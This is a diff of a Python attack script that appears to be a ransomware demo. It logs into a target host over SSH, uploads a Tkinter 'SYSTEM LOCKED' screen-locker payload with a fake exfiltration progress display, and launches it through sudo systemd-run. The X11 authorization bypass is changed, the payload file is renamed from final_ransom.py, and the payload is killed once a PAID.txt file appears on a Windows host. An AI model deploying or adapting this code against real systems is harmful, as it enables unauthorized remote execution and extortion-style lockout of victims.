@@ -62,19 +62,7 @@ def attack_kali():
     payload_script = """#!/usr/bin/env python3
 import tkinter as tk
 import time
-import subprocess
 import threading
-
-def force_fullscreen():
-    # Wait 1 full second to ensure the window is fully drawn by X11
-    time.sleep(1.0)
-    try:
-        # Only use xdotool if the window exists
-        subprocess.run(["xdotool", "search", "--name", "SYSTEM LOCKED", "windowmove", "0", "0"], check=False)
-        subprocess.run(["xdotool", "search", "--name", "SYSTEM LOCKED", "windowsize", "100%", "100%"], check=False)
-        subprocess.run(["xdotool", "search", "--name", "SYSTEM LOCKED", "windowraise"], check=False)
-    except Exception:
-        pass
 
 def background_exfil():
     for i in range(0, 101, 2):
@@ -120,8 +108,6 @@ root = tk.Tk()
 root.title("SYSTEM LOCKED")
 root.configure(background='black')
 root.overrideredirect(True)
-
-# FORCE FULLSCREEN GEOMETRY IMMEDIATELY
 screen_width = root.winfo_screenwidth()
 screen_height = root.winfo_screenheight()
 root.geometry(f"{screen_width}x{screen_height}+0+0")
@@ -149,7 +135,6 @@ btn = tk.Button(root, text="View Stolen Data (Demo)", command=show_report, bg="d
 btn.pack(side="bottom", pady=20)
 
 root.protocol("WM_DELETE_WINDOW", lambda: None)
-threading.Thread(target=force_fullscreen, daemon=True).start()
 root.mainloop()
 """
 
@@ -159,28 +144,17 @@ root.mainloop()
         ssh.connect(TARGET_KALI, username=USERNAME, password=PASSWORD, timeout=10)
         
         sftp = ssh.open_sftp()
-        with sftp.file('/tmp/final_ransom.py', 'w') as f:
+        with sftp.file('/tmp/kali_gui.py', 'w') as f:
             f.write(payload_script)
-        ssh.exec_command("chmod +x /tmp/final_ransom.py")
+        ssh.exec_command("chmod +x /tmp/kali_gui.py")
         sftp.close()
 
-        print("[*] Bypassing X11 authorization via xhost...")
-        cmd = f"echo '{PASSWORD}' | sudo -S env DISPLAY=:0 xhost +local:{USERNAME}"
+        print("[*] Bypassing X11 authorization via systemd-run...")
+        
+        cmd = f"echo '{PASSWORD}' | sudo -S systemd-run --uid={USERNAME} --scope python3 /tmp/kali_gui.py"
         stdin, stdout, stderr = ssh.exec_command(cmd)
-        stdout.channel.recv_exit_status() 
         
-        time.sleep(1) 
-
-        exec_cmd = (
-            f"export DISPLAY=:0; "
-            f"unset XAUTHORITY; "
-            f"nohup python3 /tmp/final_ransom.py > /tmp/gui_out.log 2>&1 &"
-        )
-        
-        ssh.exec_command(exec_cmd)
-        
-        print("[*] Holding connection open to let GUI initialize...")
-        time.sleep(3) 
+        time.sleep(2) 
         
         print("[+] Kali attack launched.")
         ssh.close()
@@ -213,7 +187,7 @@ def monitor_windows():
                 kill_ssh = paramiko.SSHClient()
                 kill_ssh.set_missing_host_key_policy(paramiko.AutoAddPolicy())
                 kill_ssh.connect(TARGET_KALI, username=USERNAME, password=PASSWORD, timeout=10)
-                kill_ssh.exec_command("pkill -f '[f]inal_ransom.py'")
+                kill_ssh.exec_command("pkill -f '[k]ali_gui.py'")
                 kill_ssh.close()
                 
                 win_sftp.remove('C:\\Windows\\Temp\\PAID.txt')
@@ -229,7 +203,7 @@ def monitor_windows():
         cleanup_ssh = paramiko.SSHClient()
         cleanup_ssh.set_missing_host_key_policy(paramiko.AutoAddPolicy())
         cleanup_ssh.connect(TARGET_KALI, username=USERNAME, password=PASSWORD, timeout=10)
-        cleanup_ssh.exec_command("pkill -f '[f]inal_ransom.py'")
+        cleanup_ssh.exec_command("pkill -f '[k]ali_gui.py'")
         cleanup_ssh.close()
         print("[*] Kali GUI killed.")
     finally:
